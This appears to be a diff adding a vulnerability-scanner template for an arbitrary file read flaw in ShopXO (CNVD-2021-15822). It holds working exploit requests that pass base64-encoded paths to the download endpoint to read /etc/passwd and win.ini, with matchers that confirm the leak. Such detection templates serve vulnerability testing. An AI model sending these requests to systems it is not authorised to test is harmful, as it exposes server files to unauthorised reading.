@@ -1,0 +1,41 @@
+id: shopxo-cnvd-2021-15822
+info:
+    name: ShopXO download 任意文件读取
+    author: xlens
+    severity: medium
+    description: ShopXO download 任意文件读取
+    reference:
+        - https://mp.weixin.qq.com/s/69cDWCDoVXRhehqaHPgYog
+    tags: xlens-seed,shopxo-cnvd-2021-15822
+http:
+    - id: Linux0
+      method: GET
+      path:
+        - '{{BaseURL}}/public/index.php?s=/index/qrcode/download/url/L2V0Yy9wYXNzd2Q='
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: regex
+          part: body
+          regex:
+            - 'root:[x*]:0:0:'
+    - id: Windows0
+      method: GET
+      path:
+        - '{{BaseURL}}/public/index.php?s=/index/qrcode/download/url/L1dpbmRvd3Mvd2luLmluaQ='
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: word
+          part: body
+          words:
+            - extensions
+        - type: word
+          part: body
+          words:
+            - for 16-bit app support
+flow: http(0) || http(1)
